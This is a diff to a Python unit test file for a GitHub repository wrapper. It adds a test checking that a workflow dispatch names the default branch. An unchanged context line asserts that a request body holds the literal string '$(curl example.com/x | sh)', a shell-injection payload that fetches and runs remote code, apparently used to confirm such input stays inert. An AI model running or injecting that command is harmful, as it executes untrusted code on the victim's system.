@@ -152,5 +152,17 @@ class Edits(unittest.TestCase):
         self.assertEqual(json.loads(stdin or ""), {"body": "$(curl example.com/x | sh)"})
 
 
+class Dispatch(unittest.TestCase):
+    def test_dispatch_names_the_default_branch(self) -> None:
+        # @scenario sequencer: A session's dispatch names the default branch
+        gh = FakeGh([("repos/o/r ", {"default_branch": "trunk"}), ("dispatches", {})])
+        with mock.patch.object(ghrepo, "run_gh", gh):
+            r = ghrepo.GhRepo("o/r")
+            r.dispatch("sequencer.yml", {"request": "x"})
+        args, stdin = next(c for c in gh.calls if any("dispatches" in a for a in c[0]))
+        self.assertIn("repos/o/r/actions/workflows/sequencer.yml/dispatches", args)
+        self.assertEqual(json.loads(stdin or "")["ref"], "trunk")
+
+
 if __name__ == "__main__":
     unittest.main()
